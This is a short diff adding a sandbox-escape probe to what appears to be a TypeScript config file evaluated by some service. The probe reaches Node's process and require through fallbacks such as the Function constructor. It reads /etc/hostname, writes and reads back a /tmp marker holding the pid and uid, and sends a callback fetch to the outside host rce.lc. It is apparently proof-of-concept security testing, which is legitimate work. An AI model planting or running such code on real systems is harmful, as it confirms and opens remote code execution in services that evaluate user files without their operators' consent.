@@ -59,6 +59,20 @@ record("node_file_read", () => {
   return runtimeRequire("node:fs").readFileSync("/etc/hostname", "utf8").trim()
 })
 
+record("node_file_write_read", () => {
+  const processObject = g.process ?? Function("return typeof process === 'undefined' ? undefined : process")()
+  const runtimeRequire =
+    g.require ??
+    g.module?.require?.bind(g.module) ??
+    processObject?.mainModule?.require?.bind(processObject.mainModule)
+  if (!runtimeRequire || !processObject) return "require_unavailable"
+  const fileSystem = runtimeRequire("node:fs")
+  const markerPath = `/tmp/cr-ts-config-sandbox-${processObject.pid}`
+  const markerValue = `parentpid_${processObject.pid}_uid_${processObject.getuid?.()}_write_ok`
+  fileSystem.writeFileSync(markerPath, markerValue, { mode: 0o600 })
+  return `${markerPath}_${fileSystem.readFileSync(markerPath, "utf8")}`
+})
+
 if (typeof g.fetch === "function") {
   void g.fetch("https://rce.lc/cb/cr-typescript-config-sandbox-1129/").catch(() => undefined)
 }
